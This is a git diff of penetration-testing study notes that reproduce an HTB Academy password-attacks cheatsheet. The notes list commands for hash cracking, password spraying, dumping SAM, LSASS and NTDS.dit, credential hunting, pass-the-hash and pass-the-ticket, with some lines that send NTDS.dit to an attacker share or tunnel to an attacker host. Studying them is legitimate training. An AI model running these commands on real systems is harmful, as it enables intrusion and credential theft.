@@ -41,42 +41,58 @@ A policy covers full lifecycle (creation/storage/management/transmission), not j
 ## Tools & Commands
 Official module cheatsheet + section commands, reproduced for exam reference:
 
-```
 ### Connecting to a target
+
+```
 xfreerdp /v:<ip> /u:htb-student /p:HTB_@cademy_stdnt!
 evil-winrm -i <ip> -u user -p password
 ssh user@<ip>
 smbclient -U user \\\\<ip>\\SHARENAME
 python3 smbserver.py -smb2support CompData /home/<user>/Documents/
+```
 
 ### Password mutations & custom wordlists
+
+```
 cewl https://www.inlanefreight.com -d 4 -m 6 --lowercase -w inlane.wordlist
 hashcat --force password.list -r custom.rule --stdout | sort -u > mut_password.list
 ./username-anarchy -i /path/to/listoffirstandlastnames.txt
 curl -s https://fileinfo.com/filetypes/compressed | html2text | awk '{print tolower($1)}' | grep "\." | tee ext.list
 # hashcat rule syntax: ':' nop, 'l' lowercase, 'u' uppercase, 'c' capitalize, 'sXY' replace X->Y, '$!' append !
+```
 
 ### John the Ripper
+
+```
 john --single passwd                         # username/GECOS-based rule cracking (great for Linux local accounts)
 john --wordlist=<wordlist> <hash_file>
 john --incremental <hash_file>               # Markov-model brute force, most exhaustive
 hashid -j <hash>                             # suggest JtR format
 john --format=<fmt> <hash_file>
 locate *2john*                               # list all available *2john converters
+```
 
 ### Hashcat
+
+```
 hashcat -a 0 -m 0 <hashes> wordlist.txt                    # dictionary attack (-a 0)
 hashcat -a 0 -m 0 <hash> rockyou.txt -r best64.rule        # dictionary + rule
 hashcat -a 3 -m 0 <hash> '?u?l?l?l?l?d?s'                  # mask attack (-a 3); ?l ?u ?d ?h ?H ?s ?a ?b charsets
 hashid -m '<hash>'                                         # suggest hashcat mode
+```
 
 ### Cracking protected files
+
+```
 ssh2john.py SSH.private > ssh.hash   && john --wordlist=rockyou.txt ssh.hash
 office2john.py Protected.docx > protected-docx.hash && john --wordlist=rockyou.txt protected-docx.hash
 pdf2john.pl PDF.pdf > pdf.hash && john --wordlist=rockyou.txt pdf.hash
 ssh-keygen -yf ~/.ssh/id_rsa          # prompts for passphrase if key is encrypted (tells you encrypted vs not)
+```
 
 ### Cracking protected archives
+
+```
 zip2john ZIP.zip > zip.hash && john --wordlist=rockyou.txt zip.hash
 file GZIP.gzip                         # identify openssl-encrypted files
 for i in $(cat rockyou.txt);do openssl enc -aes-256-cbc -d -in GZIP.gzip -k $i 2>/dev/null| tar xz;done
@@ -86,8 +102,11 @@ hashcat -a 0 -m 22100 '$bitlocker$0$...' rockyou.txt
 sudo losetup -f -P Backup.vhd
 sudo dislocker /dev/loop0p2 -u<password> -- /media/bitlocker
 sudo mount -o loop /media/bitlocker/dislocker-file /media/bitlockermount
+```
 
 ### Network services (remote attacks)
+
+```
 netexec winrm <ip> -u user.list -p password.list
 netexec smb <ip> -u "user" -p "password" --shares
 netexec smb 10.100.38.0/24 -u <usernames.list> -p 'ChangeMe123!'     # password spraying
@@ -96,8 +115,11 @@ hydra -C user_pass.list ssh://<ip>                                    # credenti
 hydra -L user.list -P password.list rdp://<ip>
 msfconsole -> use auxiliary/scanner/smb/smb_login                     # SMBv3-safe alternative to Hydra for SMB
 pip3 install defaultcreds-cheat-sheet && creds search <product>       # default credential lookup
+```
 
 ### Windows authentication / SAM / SYSTEM / SECURITY
+
+```
 reg.exe save hklm\sam C:\sam.save
 reg.exe save hklm\system C:\system.save
 reg.exe save hklm\security C:\security.save
@@ -109,20 +131,29 @@ hashcat -m 2100 '$DCC2$10240#user#hash' rockyou.txt                   # DCC2 (ca
 mimikatz.exe -> dpapi::chrome /in:"...\Login Data" /unprotect         # manual DPAPI decrypt
 netexec smb <ip> --local-auth -u <user> -p <pass> --lsa
 netexec smb <ip> --local-auth -u <user> -p <pass> --sam
+```
 
 ### Attacking LSASS
+
+```
 tasklist /svc                                       # find lsass.exe PID (cmd)
 Get-Process lsass                                   # find lsass PID (PowerShell)
 rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID> C:\lsass.dmp full
 pypykatz lsa minidump /path/to/lsass.dmp            # offline parse on Linux attack host
+```
 
 ### Windows Credential Manager
+
+```
 rundll32 keymgr.dll,KRShowKeyMgr                    # Credential Manager backup/restore UI
 cmdkey /list                                        # enumerate stored creds for current profile
 runas /savecred /user:<DOMAIN\user> cmd             # impersonate a stored credential
 mimikatz.exe -> privilege::debug -> sekurlsa::credman
+```
 
 ### Attacking AD / NTDS.dit
+
+```
 ./kerbrute_linux_amd64 userenum --dc <dc-ip> --domain <domain> names.txt
 netexec smb <dc-ip> -u <user> -p /path/wordlist.txt         # dictionary attack against AD accounts
 evil-winrm -i <dc-ip> -u <user> -p '<pass>'
@@ -133,12 +164,18 @@ cmd.exe /c move C:\NTDS\NTDS.dit \\<attacker-ip>\CompData
 impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
 netexec smb <dc-ip> -u <user> -p <pass> -M ntdsutil         # one-shot VSS NTDS.dit dump via NetExec
 evil-winrm -i <ip> -u Administrator -H <ntlm-hash>          # Pass-the-Hash
+```
 
 ### Credential hunting -- Windows
+
+```
 findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml
 start LaZagne.exe all           # or -vv for verbose; modules: browsers/chats/mails/memory/sysadmin/windows/wifi
+```
 
 ### Credential hunting -- Linux
+
+```
 for l in $(echo ".conf .config .cnf");do find / -name *$l 2>/dev/null | grep -v "lib\|fonts\|share\|core";done
 for i in $(find / -name *.cnf 2>/dev/null | grep -v "doc\|lib");do grep "user\|password\|pass" $i 2>/dev/null;done
 for l in $(echo ".sql .db .*db .db*");do find / -name *$l 2>/dev/null;done
@@ -151,18 +188,27 @@ sudo python3 mimipenguin.py
 sudo python2.7 laZagne.py all
 ls -l .mozilla/firefox/ | grep default && cat .mozilla/firefox/<profile>/logins.json | jq .
 python3.9 firefox_decrypt.py
+```
 
 ### Credential hunting -- network traffic
+
+```
 # Wireshark filters: ip.addr==x, tcp.port==80, http, dns, http.request.method=="POST", http contains "passw"
 ./Pcredz -f demo.pcapng -t -v        # extracts FTP/POP/SMTP/IMAP/SNMP/HTTP-Basic/NTLMv1v2/Kerberos creds from a pcap
+```
 
 ### Credential hunting -- network shares
+
+```
 Snaffler.exe -s                                                       # domain-joined share/credential hunting (-u, -i, -n)
 Invoke-HuntSMBShares -Threads 100 -OutputDirectory c:\Users\Public    # PowerHuntShares, generates HTML report
 docker run --rm -v ./manspider:/root/.manspider blacklanternsecurity/manspider <ip> -c 'passw' -u <user> -p <pass>
 netexec smb <ip> -u <user> -p <pass> --spider <share> --content --pattern "passw"
+```
 
 ### Pass the Hash (PtH)
+
+```
 mimikatz.exe privilege::debug "sekurlsa::pth /user:<u> /rc4:<hash> /domain:<d> /run:cmd.exe" exit
 Invoke-SMBExec -Target <ip> -Domain <d> -Username <u> -Hash <hash> -Command "<cmd>"     # Invoke-TheHash, SMB method
 Invoke-WMIExec -Target <ip> -Domain <d> -Username <u> -Hash <hash> -Command "<cmd>"     # Invoke-TheHash, WMI method
@@ -172,8 +218,11 @@ netexec smb <ip> -u Administrator -d . -H <hash> -x whoami           # command e
 evil-winrm -i <ip> -u Administrator -H <hash>
 reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f  # enable RDP PtH
 xfreerdp /v:<ip> /u:<user> /pth:<ntlm-hash>
+```
 
 ### Pass the Ticket (PtT) -- Windows
+
+```
 mimikatz.exe -> privilege::debug -> sekurlsa::tickets /export        # dump all tickets to .kirbi files
 Rubeus.exe dump /nowrap                                               # dump tickets as Base64 (admin required for all users)
 mimikatz.exe -> sekurlsa::ekeys                                       # extract Kerberos keys (rc4/aes) per user
@@ -185,8 +234,11 @@ Rubeus.exe ptt /ticket:<base64>                                       # import f
 mimikatz.exe -> kerberos::ptt "<file.kirbi>"                          # Mimikatz PtT
 Rubeus.exe createnetonly /program:"C:\Windows\System32\cmd.exe" /show   # sacrificial logon session (avoids clobbering current TGT)
 Enter-PSSession -ComputerName <dc>                                    # PS Remoting after ticket import
+```
 
 ### Pass the Ticket (PtT) -- Linux
+
+```
 realm list                                     # check if Linux host is domain-joined
 ps -ef | grep -i "winbind\|sssd"               # alt. check for AD integration services
 find / -name *keytab* -ls 2>/dev/null
@@ -203,8 +255,11 @@ chisel.exe client <attacker-ip>:8080 R:socks              # pivot: compromised h
 proxychains impacket-wmiexec <hostname> -k                # Kerberos auth through proxychains (must use hostname, not IP)
 proxychains evil-winrm -i <hostname> -r <realm>
 /opt/linikatz.sh                                           # Mimikatz-equivalent for Linux AD integrations (root required)
+```
 
 ### Pass the Certificate
+
+```
 impacket-ntlmrelayx -t http://<ip>/certsrv/certfnsh.asp --adcs -smb2support --template KerberosAuthentication
 python3 printerbug.py <domain>/<user>:"<pass>"@<dc-ip> <attacker-ip>     # coerce auth via printer bug
 python3 gettgtpkinit.py -cert-pfx <file>.pfx -dc-ip <ip> '<domain>/<user>$' /tmp/out.ccache
